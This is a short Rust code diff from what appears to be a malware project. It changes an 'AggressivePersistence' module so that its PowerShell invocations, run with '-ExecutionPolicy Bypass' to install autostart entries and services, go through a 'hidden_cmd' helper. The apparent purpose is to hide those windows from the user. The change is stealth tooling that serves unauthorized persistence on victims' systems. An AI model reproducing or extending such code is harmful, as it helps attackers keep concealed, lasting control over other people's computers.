@@ -7,7 +7,7 @@
 use std::env;
 use std::fs;
 use std::path::{Path, PathBuf};
-use std::process::Command;
+use crate::utils::hidden_cmd::hidden_cmd;
 use log::{info, warn, error, debug};
 use tokio::time::{sleep, Duration};
 use std::sync::Arc;
@@ -237,7 +237,7 @@ impl AggressivePersistence {
                 self.exe_path.parent().unwrap_or(Path::new("")).display()
             );
             
-            let _ = Command::new("powershell")
+            let _ = hidden_cmd("powershell")
                 .args(&["-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", &ps_script])
                 .output();
         }
@@ -336,7 +336,7 @@ X-GNOME-Autostart-enabled=true
             self.exe_path.display()
         );
         
-        let output = Command::new("powershell")
+        let output = hidden_cmd("powershell")
             .args(&["-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", &ps_script])
             .output();
         
@@ -524,7 +524,7 @@ X-GNOME-Autostart-enabled=true
                 self.service_name
             );
             
-            let _ = Command::new("powershell")
+            let _ = hidden_cmd("powershell")
                 .args(&["-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", &ps_script])
                 .output();
         }
